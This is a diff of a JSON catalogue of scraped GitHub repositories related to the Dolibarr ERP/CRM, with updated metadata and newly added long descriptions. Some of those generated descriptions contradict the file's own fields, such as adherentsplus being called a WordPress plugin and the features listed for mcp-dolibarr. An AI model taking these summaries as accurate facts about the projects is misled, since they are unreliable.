@@ -1,8 +1,8 @@
 {
   "slug": "dolibarr",
-  "scrapedAt": "2026-12-04T08:39:00.621438+00:00",
+  "scrapedAt": "2026-12-07T18:22:23.592519+00:00",
   "source": "scrapy-github",
-  "totalRepos": 38,
+  "totalRepos": 34,
   "projects": [
     {
       "slug": "dolibarr-docker",
@@ -12,12 +12,12 @@
       "stars": 132,
       "author": "Dolibarr",
       "avatar": "https://avatars.githubusercontent.com/u/877491?v=4",
-      "desc": "Official Dolibarr docker images. Based on the work of Garcia MICHEL (tuxgasy)",
+      "desc": "Dolibarr/dolibarr provides official Docker images for the open-source Dolibarr ERP/CRM suite, enabling quick deployment on Linux x86-64 and ARMv8 systems; users link the image to a database container such as MariaDB or MySQL via Docker Compose.",
       "demo": "https://hub.docker.com/r/dolibarr/dolibarr",
       "repoUrl": "https://github.com/Dolibarr/dolibarr-docker",
       "long1": "Official Dolibarr docker images. Based on the work of Garcia MICHEL (tuxgasy). Maintained by Dolibarr on GitHub, where it has earned 132 stars from the community.",
       "long2": "It's actively developed around docker, dolibarr, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\n\ndolibarr-docker is a Docker image that packages the Dolibarr ERP/CRM web suite for quick deployment in containerized environments. The image bundles PHP and the official Dolibarr source code, enabling developers to spin up a fully functional Dolibarr instance with minimal configuration. It targets teams that need an isolated, reproducible Dolibarr installation for testing, staging, or production use without managing server dependencies manually.\n\nThe project provides a ready-to-run image on Docker Hub (`dolibarr/dolibarr`) and includes detailed guidance on linking the web container to a database such as MariaDB or MySQL. By using Docker Compose files supplied in the repository, users can create persistent volumes for databases, documents, and custom modules, ensuring data survives container restarts and upgrades.\n\n# Key Features\n\n- **Official Docker Hub image** – The `dolibarr/dolibarr` tag is maintained on Docker Hub with support for Linux x86-64 (amd64) and ARMv8 64-bit (arm64v8).  \n- **Zero-config database integration** – The image does not contain a database; it expects a linked MariaDB or MySQL container. Example `docker-compose.yml` files show how to set environment variables (`MYSQL_ROOT_PASSWORD`, `MYSQL_DATABASE`, etc.) and volume mounts for persistent storage.  \n- **Automatic installation on first boot** – Setting `DOLI_INSTALL_AUTO=1` in the Compose file triggers an automated Dolibarr setup, creating the admin user (default credentials: `admin/admin`) and optionally loading demo data (`DOLI_INIT_DEMO=1`).  \n- **Environment-driven customization** – A comprehensive list of environment variables is provided to tailor the installation: database connection details, URL root, admin credentials, module activation (`DOLI_ENABLE_MODULES`), company information (`DOLI_COMPANY_NAME`, `DOLI_COMPANY_COUNTRYCODE`), authentication method (`DOLI_AUTH`), LDAP configuration, cron scheduling (`DOLI_CRON=1`), and PHP timezone.  \n- **Persistent data volumes** – The Compose examples create host directories (`/home/dolibarr_mariadb`, `/home/dolibarr_documents`, `/home/dolibarr_custom`) that are mounted into the container to store database files, uploaded documents, and custom modules. This design keeps user data safe across image upgrades.  \n- **Upgrade workflow** – To upgrade Dolibarr, users pull a newer image (`docker-compose pull`), remove the `install.lock` file from the persistent document volume, and restart containers. The `DOLI_INSTALL_AUTO` flag ensures database migration during the next boot.  \n- **Extensible examples** – The repository includes additional Compose snippets for common scenarios: running with a cron service, using Let’s Encrypt certificates, deploying behind Traefik, managing secrets, or connecting to an external MySQL server.\n\n# Ecosystem and Community\n\nThe Dolibarr Docker project is part of the broader Dolibarr ecosystem. It relies on the official PHP base image and the upstream Dolibarr source code repository. Documentation is available directly in the Docker Hub description and through linked examples that cover advanced configurations such as LDAP authentication, cron jobs, and reverse-proxy setups. Community support can be accessed via the Dolibarr forums and mailing lists, where users discuss deployment strategies and troubleshoot container-specific issues.",
       "stack": [
         "Shell",
         "Docker",
@@ -61,12 +61,12 @@
       "stars": 72,
       "author": "Monogramm",
       "avatar": "https://avatars.githubusercontent.com/u/32402364?v=4",
-      "desc": ":whale: :elephant: Docker image for Dolibarr.",
+      "desc": "Monogramm/docker-dolibarr provides a Docker image that runs Dolibarr ERP & CRM with full database configuration, production mode, HTTPS enforcement via reverse proxy, and automated upgrades.",
       "demo": "https://github.com/Dolibarr/dolibarr",
       "repoUrl": "https://github.com/Monogramm/docker-dolibarr",
       "long1": ":whale: :elephant: Docker image for Dolibarr. Maintained by Monogramm on GitHub, where it has earned 72 stars from the community.",
       "long2": "It's actively developed around docker, dolibarr, php, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\nDocker-Dolibarr is a set of ready-to-run Docker images that bundle the Dolibarr ERP & CRM application with PHP and either Apache or PHP-FPM. The project provides prebuilt images for multiple Dolibarr releases, including 16.0.x, 15.0.x, down to 11.0.x, as well as a development branch. Each image is built from the official PHP Docker base and contains all files needed to launch Dolibarr in a containerized environment.\n\nThe images are designed for developers who want to spin up a local or production instance of Dolibarr quickly without manual installation steps. By exposing port 80 on the Apache variant and port 9000 on the FPM variant, users can integrate the containers into micro-service stacks or compose them with reverse proxies that handle HTTPS termination.\n\n# Key Features\n- **Multiple release support** – Tags such as `16.0.1-apache`, `15.0.3-fpm-alpine`, and `develop-fpm` allow you to choose a specific Dolibarr version or the latest development snapshot.\n- **Architecture-aware builds** – Images are available for amd64, i386, arm32v5, arm32v6, arm32v7, arm64v8, and ppc64le, ensuring compatibility with a wide range of hardware platforms.\n- **Apache and FPM options** – The `apache` tag bundles Dolibarr with an Apache web server for quick deployment. The `fpm` tag provides a lightweight PHP-FPM container that can be paired with any external web server or reverse proxy.\n- **Automatic configuration support** – Setting the environment variable `DOLI_AUTO_CONFIGURE` enables the image to perform initial database setup and configuration when first started, simplifying bootstrap in new environments.\n- **Docker Hub integration** – Images are published on Docker Hub under `monogramm/docker-dolibarr`, with automated builds triggered by commits. Pull counts and size badges provide visibility into usage and resource footprint.\n\n# Ecosystem and Community\nThe project is released under the AGPL v3 license, ensuring that any derivative work remains open source. Documentation for building and running the images is available in the repository’s README, which also links to the official Dolibarr GitHub page for application-specific guidance. The Dockerfiles reference upstream PHP images from the Docker Hub registry, allowing users to trace base image provenance.\n\n# Use Cases\n- **Local development** – Run `docker run -d -e DOLI_AUTO_CONFIGURE='' -p 8080:80 monogramm/docker-dolibarr` to launch a Dolibarr instance on port 8080 for testing or prototyping.\n- **Micro-service deployment** – Deploy the FPM image alongside an Nginx or Traefik container, mapping the FastCGI port internally while exposing HTTPS through a reverse proxy.\n- **Continuous integration pipelines** – Use the Alpine variants (`*-fpm-alpine`) in CI jobs to reduce build times and image size when only PHP runtime is required.\n\nThese scenarios illustrate how Docker-Dolibarr can accelerate setup for developers, testers, and operations teams working with Dolibarr.",
       "stack": [
         "Shell",
         "Docker",
@@ -110,19 +110,19 @@
       "stars": 71,
       "author": "DoliCloud",
       "avatar": "https://avatars.githubusercontent.com/u/95892431?v=4",
-      "desc": "The DoliMods is the repository of the Dolibarr ERP CRM modules, developed by the DoliCloud.com team.",
+      "desc": "DoliMods hosts Dolibarr ERP/CRM modules developed by DoliCloud.com, providing extensions that enable users to customize and enhance their business management suite without coding.",
       "demo": "https://www.dolibarr.org",
       "repoUrl": "https://github.com/DoliCloud/DoliMods",
       "long1": "The DoliMods is the repository of the Dolibarr ERP CRM modules, developed by the DoliCloud.com team. Maintained by DoliCloud on GitHub, where it has earned 71 stars from the community.",
       "long2": "It's actively developed around dolibarr, modules, addons, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\n\nDoliMods is an open-source collection of modules designed to extend the functionality of business management software. It offers a modular approach that allows users to add only the features they need without altering core code. The project targets small and medium enterprises, freelancers, and associations that require flexible extensions for their ERP or CRM workflows.\n\n# Key Features\n\n- **Modular architecture** – Each module can be installed independently, enabling selective activation of capabilities such as advanced reporting, custom fields, or integration hooks.\n- **Low-code builder support** – The Module Builder assistant lets non-developers create new modules by configuring forms and database tables through a graphical interface. When the builder does not cover all needs, developers can still extend functionality with custom code.\n- **Cross-platform compatibility** – Modules are compatible with installations running on Windows, macOS, Linux, or Docker containers, matching the host software’s deployment options.\n- **Open source licensing** – The project is released under an open license that permits modification and redistribution, encouraging community contributions.\n\n# Ecosystem and Community\n\nThe DoliMods ecosystem benefits from extensive documentation, a public forum for support, and a marketplace of additional add-ons. Users can access:\n\n- **Official documentation** – Guides on installation, configuration, and module development are available online.\n- **Community forums** – A public discussion board allows users to ask questions, share solutions, and report issues.\n- **Marketplace integration** – The project links to a central repository where thousands of external add-ons can be discovered and installed.\n\n# Use Cases\n\nOrganizations use DoliMods to tailor their business software for specific needs:\n\n- Adding custom fields to customer records without modifying the core database schema.\n- Implementing automated workflows that trigger on sales order creation or invoice payment.\n- Extending reporting capabilities with new dashboards or export formats.\n- Integrating third-party services such as email marketing platforms or accounting APIs through dedicated modules.",
       "stack": [
         "PHP",
         "Dolibarr",
         "Modules",
         "Addons"
       ],
-      "updated": "yesterday",
+      "updated": "5 days ago",
       "pushedAt": "2026-12-02T17:53:41-06:00",
       "license": "GPL-3.0",
       "langs": [
@@ -159,61 +159,6 @@
       "addedAt": "2026-07-15T22:28:33.025070+00:00"
     },
     {
-      "slug": "dolidroid",
-      "name": "DoliDroid",
-      "fullName": "DoliCloud/DoliDroid",
-      "category": "Dashboards",
-      "stars": 70,
-      "author": "DoliCloud",
-      "avatar": "https://avatars.githubusercontent.com/u/95892431?v=4",
-      "desc": "DoliDroid is the free Android client for Dolibarr ERP CRM. It is not a standalone program. It is a front end to use an online hosted Dolibarr ERP CRM https://www.dolibarr.org",
-      "demo": null,
-      "repoUrl": "https://github.com/DoliCloud/DoliDroid",
-      "long1": "DoliDroid is the free Android client for Dolibarr ERP CRM. It is not a standalone program. It is a front end to use an online hosted Dolibarr ERP CRM https://www.dolibarr.org. Maintained by DoliCloud on GitHub, where it has earned 70 stars from the community.",
-      "long2": "It's actively developed around android, dolibarr, erp, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
-      "stack": [
-        "JavaScript",
-        "Android",
-        "Dolibarr",
-        "Erp",
-        "Crm"
-      ],
-      "updated": "5 weeks ago",
-      "pushedAt": "2026-10-29T17:50:44-06:00",
-      "license": "GPL-3.0",
-      "langs": [
-        {
-          "name": "JavaScript",
-          "pct": 62,
-          "size": 0
-        },
-        {
-          "name": "Java",
-          "pct": 19,
-          "size": 0
-        },
-        {
-          "name": "SCSS",
-          "pct": 19,
-          "size": 0
-        }
-      ],
-      "versions": [],
-      "topics": [
-        "android",
-        "dolibarr",
-        "erp",
-        "crm",
-        "mobile",
-        "smartphone"
-      ],
-      "forks": 27,
-      "issues": 6,
-      "watchers": 5,
-      "addedAt": "2026-07-15T22:28:33.025070+00:00"
-    },
-    {
       "slug": "dolibarr-community-modules",
       "name": "dolibarr-community-modules",
       "fullName": "Dolibarr/dolibarr-community-modules",
@@ -221,19 +166,19 @@
       "stars": 62,
       "author": "Dolibarr",
       "avatar": "https://avatars.githubusercontent.com/u/877491?v=4",
-      "desc": "The repository for community some official modules that can't be embedded into the core",
+      "desc": "Dolibarr/dolibarr-community-modules hosts community-approved modules that cannot be bundled into Dolibarr’s core; each module resides in its own directory and an automatically generated index.yaml lists them for direct installation via the Dolibarr setup page.",
       "demo": null,
       "repoUrl": "https://github.com/Dolibarr/dolibarr-community-modules",
       "long1": "The repository for community some official modules that can't be embedded into the core. Maintained by Dolibarr on GitHub, where it has earned 62 stars from the community.",
       "long2": "It's actively developed around community, dolibarr, modules, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\ndolibarr-community-modules is a PHP repository that hosts official modules created by the Dolibarr community. It collects individual module directories and automatically generates an `index.yaml` file from each module’s own `index.yaml`. The generated file is what Dolibarr downloads to display the list of external community modules available for direct installation through its modules setup page. This project serves developers who want a single source of truth for all community-approved modules that cannot be embedded into the core.\n\n# Key Features\n- **Centralized module registry** – Aggregates individual module directories, each containing a compliant `index.yaml`, into one master index file.\n- **Automated generation** – Uses a script to read every module’s metadata and produce an up-to-date `index.yaml` that Dolibarr consumes for module discovery.\n- **Compliance enforcement** – Requires each subdirectory to follow the official [Rules for community modules](https://wiki.dolibarr.org/index.php/Modules_-_Rules_for_community_modules), ensuring consistency across all listed modules.\n- **Version release guidance** – Provides maintainers with a clear path for releasing module versions, including documentation on how to update the master index after changes.\n- **PHP-based implementation** – Written in PHP, making it easy to integrate into existing Dolibarr development workflows or CI pipelines.\n\nThis repository is the backbone that keeps community modules discoverable and installable directly from within Dolibarr’s module setup interface.",
       "stack": [
         "PHP",
         "Community",
         "Dolibarr",
         "Modules"
       ],
-      "updated": "yesterday",
+      "updated": "5 days ago",
       "pushedAt": "2026-12-02T17:53:40-06:00",
       "license": "GPL-3.0",
       "langs": [
@@ -293,12 +238,12 @@
       "stars": 39,
       "author": "DoliCloud",
       "avatar": "https://avatars.githubusercontent.com/u/95892431?v=4",
-      "desc": "This project is the offical repository to store sources of the DoliMed module, a module for Dolibarr ERP CRM Open Source software, to manage a medical center.",
+      "desc": "DoliMed is an open-source Electronic Medical Records system built on Dolibarr ERP/CRM, providing doctors and medical centers tools to manage patients, consultations, documents, and staff permissions in a secure, multi-user web interface.",
       "demo": "https://www.dolimed.com",
       "repoUrl": "https://github.com/DoliCloud/DoliMed",
       "long1": "This project is the offical repository to store sources of the DoliMed module, a module for Dolibarr ERP CRM Open Source software, to manage a medical center. Maintained by DoliCloud on GitHub, where it has earned 39 stars from the community.",
       "long2": "It's actively developed around dolimed, dolibarr, module, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\nDoliMed EMR is an open-source Electronic Medical Records (EMR) web suite designed for doctors, dentists, nurses, and other healthcare providers. It extends the Dolibarr ERP & CRM platform with a dedicated medical module, enabling caregivers to manage patients, consultations, documents, and billing in one place.\n\n# Key Features\n- **Patient management** – store personal data, medical history, and treatment plans.  \n- **Consultation scheduling** – book appointments, track visit notes, and generate reports.  \n- **Document handling** – upload, link, and share PDFs, images, and prescriptions securely.  \n- **Multi-user access** – granular backoffice permissions for staff and groups; front-office view per customer/supplier.  \n- **Easy installation** – one-click setup on local servers or cloud instances; works on Linux, Windows, macOS.  \n- **Free & open source** – released under GPL v3+, no licensing fees.  \n- **Optimized performance** – fast page loads even with large databases; compatible with all bandwidths (LAN, 3G).  \n- **Cloud trial** – 15-day free demo available through DoliCloud.  \n- **Extensible via Dolistore** – add plugins and addons from the official marketplace.\n\n# Ecosystem and Community\nDoliMed integrates directly with the Dolibarr ERP & CRM ecosystem. The module can be installed on any existing Dolibarr instance (9.0 to 15.*) or deployed as a standalone application. Users can extend functionality through the Dolistore market place, where additional medical-specific addons are available. Documentation and tutorials are hosted on the official DoliMed website, and a public demo is accessible at  (login: demo / demo).\n\n# Use Cases\n- **General practice** – track patient histories, schedule visits, and issue prescriptions.  \n- **Dental offices** – manage treatment plans, imaging files, and billing for dental procedures.  \n- **Nursing homes** – coordinate care schedules, medication logs, and resident records.  \n- **Medical centers** – centralize multi-specialty data, share documents across departments, and generate compliance reports.\n\nThese scenarios illustrate how DoliMed supports everyday clinical workflows while keeping patient information secure and accessible.",
       "stack": [
         "PHP",
         "Dolimed",
@@ -306,7 +251,7 @@
         "Module",
         "Medecine"
       ],
-      "updated": "yesterday",
+      "updated": "5 days ago",
       "pushedAt": "2026-12-02T17:53:41-06:00",
       "license": "GPL-3.0",
       "langs": [
@@ -356,12 +301,12 @@
       "stars": 25,
       "author": "ptibogxiv",
       "avatar": "https://avatars.githubusercontent.com/u/3135833?u=a4757fb33fc6cc1b170d7edecb2c3d31e4b765d5&v=4",
-      "desc": "This plugin will interface your Dolibarr within a customer interface in WordPress",
+      "desc": "Doliconnect is a WordPress plugin that integrates Dolibarr ERP/CRM into a client area, synchronizing essential customer data in real time while fetching other information on demand via REST API.",
       "demo": "https://www.ptibogxiv.eu",
       "repoUrl": "https://github.com/ptibogxiv/doliconnect",
       "long1": "This plugin will interface your Dolibarr within a customer interface in WordPress. Maintained by ptibogxiv on GitHub, where it has earned 25 stars from the community.",
       "long2": "It's actively developed around dolibarr, erp, crm, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction  \nDoliconnect is a PHP plugin that connects Dolibarr ERP/CRM to a client-area on a website. It synchronises essential customer data in real time, keeping the web interface lightweight while all detailed information is accessed through Dolibarr’s REST API. The plugin handles user, member, invoice and order management directly within Dolibarr, providing a unified experience for customers who log into the site.\n\n# Key Features  \n- **Real-time synchronization** between WordPress users and Dolibarr tiers, members, and users.  \n- **Lightweight integration**: only critical data is stored locally; other details are fetched on demand via REST, with temporary caching to preserve speed.  \n- **Full customer lifecycle management** – registration, membership, invoicing, orders, proposals, and donations are processed instantly in Dolibarr.  \n- **Stripe support** for online payments through the integrated e-commerce flow.  \n- **GDPR compliance** by limiting local storage of personal data and relying on Dolibarr’s secure handling.  \n- **Demo available online**, allowing quick evaluation before deployment.\n\n# Use Cases  \n- Businesses using Dolibarr who want a dedicated client portal without duplicating data.  \n- Organizations needing to process donations or memberships through a web interface while keeping all financial records in Dolibarr.  \n- Sites that require secure, real-time invoicing and order management linked directly to an ERP system.",
       "stack": [
         "JavaScript",
         "Dolibarr",
@@ -438,12 +383,12 @@
       "stars": 24,
       "author": "DolibarrLabs",
       "avatar": "https://avatars.githubusercontent.com/u/73725470?v=4",
-      "desc": "An advanced module builder for Dolibarr ERP/CRM",
+      "desc": "DolibarrLabs/damb is an advanced module builder that lets Dolibarr users create and manage custom modules for ERP/CRM functions, simplifying installation and updates through the DoliStore interface.",
       "demo": "https://www.dolistore.com/en/modules/1121-Advanced-Module-Builder.html",
       "repoUrl": "https://github.com/DolibarrLabs/damb",
       "long1": "An advanced module builder for Dolibarr ERP/CRM. Maintained by DolibarrLabs on GitHub, where it has earned 24 stars from the community.",
       "long2": "It's actively developed around dolibarr, module, builder, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\ndamb is an Advanced Module Builder designed to simplify the creation of custom modules for ERP and CRM systems. The tool provides a web-based interface that guides developers through module configuration, code generation, and deployment. It targets users who need to extend their business software without writing boilerplate code from scratch.\n\nThe builder supports multiple Dolibarr versions (V6 through V14) and can be installed by downloading the ZIP archive from the official site or via the DoliStore “Install/Deploy module” tab in newer releases. Once uncompressed, the module appears in the system’s module list ready for activation. The project is maintained on GitHub under the repository `AXeL-dev/damb` and receives regular updates, with the latest release dated 05/22/2026.\n\n# Key Features\n- **Visual Module Configuration** – A step-by-step wizard lets users define module names, descriptions, and target Dolibarr versions without editing code manually.\n- **Code Generation** – The builder automatically creates PHP files, language strings, and database schema updates based on the user’s selections.\n- **Version Compatibility** – Supports Dolibarr V6 to V14, ensuring that generated modules work across a wide range of installations.\n- **Easy Installation Workflow** – Download the ZIP archive, place it in the root or custom directory of your ERP/CRM installation, unzip, and activate through the module interface. For Dolibarr 7.0+, installation can be performed directly from the “Install/Deploy module” tab.\n- **Update Management** – Users can retrieve the latest version via their order history on DoliStore, ensuring that modules stay current with platform changes.\n\nThe builder’s documentation is available through the project website and GitHub repository, providing guidance on installation, configuration, and troubleshooting.",
       "stack": [
         "PHP",
         "Dolibarr",
@@ -489,12 +434,12 @@
       "stars": 21,
       "author": "Dolibarr",
       "avatar": "https://avatars.githubusercontent.com/u/877491?v=4",
-      "desc": "A project to contains all Open source resources for integration or migration from/to external applications",
+      "desc": "Dolibarr/integration-resources is a Python repository that aggregates non-official open-source tools for integrating Dolibarr with external applications, migrating data to and from Dolibarr, and performing large-scale updates within Dolibarr.",
       "demo": null,
       "repoUrl": "https://github.com/Dolibarr/dolibarr-integration-resources",
       "long1": "A project to contains all Open source resources for integration or migration from/to external applications. Maintained by Dolibarr on GitHub, where it has earned 21 stars from the community.",
       "long2": "It's actively developed around dolibarr, migration, integration, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction  \ndolibarr-integration-resources is a Python project that aggregates open-source resources for integrating or migrating data between external applications and Dolibarr. It serves developers who need reusable scripts, templates, or guidelines to connect Dolibarr with other systems, move from an external application into Dolibarr, export data out of Dolibarr, or perform large internal updates.\n\n# Key Features  \n- **Comprehensive resource collection**: A curated list of non-official tools and code snippets that facilitate integration, migration, and mass data updates.  \n- **Python-based organization**: All resources are organized in a Python repository structure, making it easy to browse, clone, or extend with additional scripts.  \n- **Clear focus on Dolibarr workflows**: Each resource is documented with its intended use case—whether importing from an external source, exporting to another system, or updating records within Dolibarr itself.  \n\n# Use Cases  \n- **External application integration**: Developers can pull data from a CRM or ERP into Dolibarr using provided scripts.  \n- **Data migration to Dolibarr**: Scripts that transform and load legacy database tables into Dolibarr’s schema.  \n- **Exporting from Dolibarr**: Resources for extracting customer, invoice, or product information to feed into another platform.  \n- **Massive internal updates**: Tools designed to bulk-update fields or records inside Dolibarr without manual intervention.",
       "stack": [
         "Python",
         "Dolibarr",
@@ -541,12 +486,12 @@
       "stars": 18,
       "author": "digitalfactorysn",
       "avatar": "https://avatars.githubusercontent.com/u/165400865?v=4",
-      "desc": "🚀 MCP Server complet pour Dolibarr ERP/CRM — Compatible Claude, Cursor, Windsurf. 55+ outils couvrant tous les modules Dolibarr.",
+      "desc": "digitalfactorysn/mcp-dolibarr provides a complete MCP server for Dolibarr ERP/CRM, offering compatibility with Claude, Cursor, and Windsurf, and includes over 55 tools covering all Dolibarr modules.",
       "demo": "https://digitalfactory.sn",
       "repoUrl": "https://github.com/digitalfactorysn/mcp-dolibarr",
       "long1": "🚀 MCP Server complet pour Dolibarr ERP/CRM — Compatible Claude, Cursor, Windsurf. 55+ outils couvrant tous les modules Dolibarr. Maintained by digitalfactorysn on GitHub, where it has earned 18 stars from the community.",
       "long2": "It's actively developed around accounting, ai, claude, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\nmcp-dolibarr is a TypeScript library that implements the Model-Context-Protocol (MCP) to connect accounting, invoicing, CRM and ERP systems with artificial intelligence services such as Claude. The library provides typed interfaces for common business entities—customers, invoices, products—and exposes functions that translate these entities into context objects understood by AI models. It is designed for developers building digital factory solutions who need a consistent way to feed structured business data into generative AI workflows.\n\n# Key Features\n- **Typed MCP implementation** – All core business objects are represented with TypeScript interfaces that enforce schema consistency across the application stack.\n- **AI integration helpers** – Convenience functions wrap calls to Claude, automatically formatting prompts and parsing responses for invoice generation, customer segmentation or ERP reporting.\n- **Invoicing support** – Create, update, and retrieve invoices through a unified API surface; the library handles currency conversion, tax calculations, and status tracking.\n- **CRM connectivity** – Manage contacts, leads, and opportunities with simple CRUD operations that map directly to MCP context objects.\n- **ERP orchestration** – Synchronize inventory levels, purchase orders, and financial ledgers by converting ERP data into AI-ready contexts and back again.\n- **Extensible plugin system** – Add custom adapters for other AI providers or legacy systems without modifying the core library code.\n- **Documentation and examples** – A comprehensive README and example scripts demonstrate typical workflows such as generating a sales report with Claude or automating invoice approvals.\n\nThe mcp-dolibarr project is maintained under an open-source license, allowing teams to integrate it into their own digital factory stacks.",
       "stack": [
         "TypeScript",
         "Accounting",
@@ -554,7 +499,7 @@
         "Claude",
         "Crm"
       ],
-      "updated": "1 week ago",
+      "updated": "2 weeks ago",
       "pushedAt": "2026-11-26T05:53:09-06:00",
       "license": "MIT",
       "langs": [
@@ -600,19 +545,19 @@
       "stars": 17,
       "author": "YunoHost-Apps",
       "avatar": "https://avatars.githubusercontent.com/u/18501020?v=4",
-      "desc": "Dolibarr ERP & CRM is a modern software to manage your organization's activity. This is an integration of Dolibarr in YunoHost",
+      "desc": "YunoHost-Apps/dolibarr_ynh provides a ready-to-install YunoHost package that integrates Dolibarr ERP & CRM, allowing users to manage business activities such as sales, accounting, HR and projects with minimal setup.",
       "demo": "https://www.dolibarr.org/",
       "repoUrl": "https://github.com/YunoHost-Apps/dolibarr_ynh",
       "long1": "Dolibarr ERP & CRM is a modern software to manage your organization's activity. This is an integration of Dolibarr in YunoHost. Maintained by YunoHost-Apps on GitHub, where it has earned 17 stars from the community.",
       "long2": "It's actively developed around dolibarr, yunohost-apps, yunohost, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\ndolibarr_ynh is a YunoHost application that installs the Dolibarr Open Source ERP and CRM suite on a YunoHost server. It provides an all-in-one web interface for small to medium businesses, freelancers, associations, or any organization needing customer relationship management, sales, finance, inventory, and project tracking in one place.\n\nThe app bundles the latest stable Dolibarr release (currently 24.0.4) with its required PHP environment, database, and configuration files, allowing users to deploy a fully functional ERP/CRM system with a single command from the YunoHost interface. The installation process is automated, so administrators can focus on configuring business rules rather than managing dependencies.\n\n# Key Features\n- **Integrated modules**: Dolibarr ships with pre-connected modules for CRM, sales proposals, orders, contracts, help desk tickets, knowledge base, HR management, expense reporting, timesheets, recruitment, membership, CMS/website, POS, product and stock management, purchasing, manufacturing, finance, billing, bank reconciliation, double-entry accounting, marketing, emailing, surveys, productivity tasks, agenda, API connectivity, import/export, and a module builder for custom extensions.\n- **One-click upgrade**: The YunoHost app automatically pulls the newest Dolibarr version, preserving all data. Administrators can update at any time without losing configuration or customizations.\n- **Low-code customization**: The Module Builder assistant lets users add new fields or modules through a visual interface, reducing the need for code changes. For more advanced needs, developers can create PHP extensions following Dolibarr’s open-source guidelines.\n- **Multi-platform support**: Dolibarr runs on Windows, macOS, Linux, and Docker containers. The YunoHost package installs it in a containerized environment that isolates it from the host system while keeping data persistent across updates.\n- **Extensible ecosystem**: Thousands of community-developed add-ons are available through the Dolibarr marketplace. Users can download additional modules directly from the Dolibarr interface or install them manually via YunoHost’s package manager.\n\n# Ecosystem and Community\nDolibarr is maintained by an international volunteer base that includes developers, translators, testers, and designers. The project offers extensive documentation covering installation, configuration, API usage, and module development. Community support is available through public forums where users discuss upgrades, customizations, and troubleshooting. Partners worldwide provide professional services for deployment, customization, and integration with other business tools.\n\nThe YunoHost app itself follows the YunoHost packaging guidelines, ensuring that updates to the underlying operating system or PHP stack are handled automatically. Users can manage the application through the YunoHost web interface, where they can view logs, adjust configuration files, or trigger manual upgrades.\n\n# Use Cases\n- **Small business management**: Track customers, sales opportunities, invoices, and inventory from a single dashboard.\n- **Freelancers**: Create proposals, bill clients, and monitor time spent on projects without separate accounting software.\n- **Associations**: Manage memberships, collect dues, schedule events, and maintain member records in one place.\n- **Manufacturing firms**: Control production orders, track raw material usage, and reconcile finished goods with sales data.\n\nThese scenarios demonstrate how dolibarr_ynh delivers a complete ERP/CRM solution that can be deployed quickly on YunoHost servers.",
       "stack": [
         "Shell",
         "Dolibarr",
         "Yunohost Apps",
         "Yunohost"
       ],
-      "updated": "4 days ago",
+      "updated": "1 week ago",
       "pushedAt": "2026-11-29T15:41:43-06:00",
       "license": "AGPL-3.0",
       "langs": [
@@ -660,6 +605,71 @@
       "addedAt": "2026-07-15T22:28:33.025070+00:00"
     },
     {
+      "slug": "adherentsplus",
+      "name": "adherentsplus",
+      "fullName": "ptibogxiv/adherentsplus",
+      "category": "Dashboards",
+      "stars": 16,
+      "author": "ptibogxiv",
+      "avatar": "https://avatars.githubusercontent.com/u/3135833?u=a4757fb33fc6cc1b170d7edecb2c3d31e4b765d5&v=4",
+      "desc": "AdherentsPlus is a Dolibarr module that manages members (adhérents) and synchronizes them with WordPress via the Doliconnect plugin, enabling real-time client, member, and billing data exchange while keeping WordPress lightweight.",
+      "demo": "https://www.ptibogxiv.net",
+      "repoUrl": "https://github.com/ptibogxiv/adherentsplus",
+      "long1": "New adherent module for Dolibarr, comptible with my module Doliconnect for Wordpress/Dolibarr sync. Maintained by ptibogxiv on GitHub, where it has earned 16 stars from the community.",
+      "long2": "It's actively developed around dolibarr, erp, membership, and is a solid reference for anyone building with these tools.",
+      "descriptionMd": "# Introduction\nadherentsplus is a WordPress plugin that connects your site to an external ERP/CRM system for real-time membership and subscription management. It synchronizes only essential client data, keeping WordPress lightweight while handling member registration, billing, and orders directly in the backend system. The plugin uses REST APIs to fetch additional information on demand without storing it locally, except for temporary caching.\n\n# Key Features\n- **Real-time synchronization** between WordPress users, ERP tiers, and membership records.\n- **Lightweight integration**: only critical data is mirrored; other details are retrieved via API calls.\n- **RESTful access** to full member information on demand, avoiding local storage.\n- **Automatic billing and order handling** performed in the ERP system.\n- **Cache-based performance optimization** for quick page loads.\n- **Dedicated demo site** available online for testing.\n\n# Ecosystem and Community\nThe plugin is distributed as a WordPress add-on. It integrates with standard WordPress user management and relies on an external ERP/CRM that exposes REST endpoints. Documentation and community support are provided through the plugin’s website, where users can access demos, FAQs, and submit feedback for improvements.",
+      "stack": [
+        "PHP",
+        "Dolibarr",
+        "Erp",
+        "Membership",
+        "Crm"
+      ],
+      "updated": "2 months ago",
+      "pushedAt": "2026-10-04T12:21:12-06:00",
+      "license": "GPL-3.0",
+      "langs": [
+        {
+          "name": "PHP",
+          "pct": 100,
+          "size": 0
+        }
+      ],
+      "versions": [
+        {
+          "url": "https://github.com/ptibogxiv/adherentsplus/releases/tag/19.0.2",
+          "name": "19.0.2"
+        },
+        {
+          "url": "https://github.com/ptibogxiv/adherentsplus/releases/tag/18.0.3",
+          "name": "18.0.3"
+        },
+        {
+          "url": "https://github.com/ptibogxiv/adherentsplus/releases/tag/18.0.1",
+          "name": "18.0.1"
+        },
+        {
+          "url": "https://github.com/ptibogxiv/adherentsplus/releases/tag/18.0.0",
+          "name": "18.0.0"
+        },
+        {
+          "url": "https://github.com/ptibogxiv/adherentsplus/releases/tag/17.0.3",
+          "name": "17.0.3"
+        }
+      ],
+      "topics": [
+        "dolibarr",
+        "erp",
+        "membership",
+        "crm",
+        "subscription"
+      ],
+      "forks": 8,
+      "issues": 8,
+      "watchers": 8,
+      "addedAt": "2026-07-15T22:28:33.025070+00:00"
+    },
+    {
       "slug": "dolibarr-ksef-module",
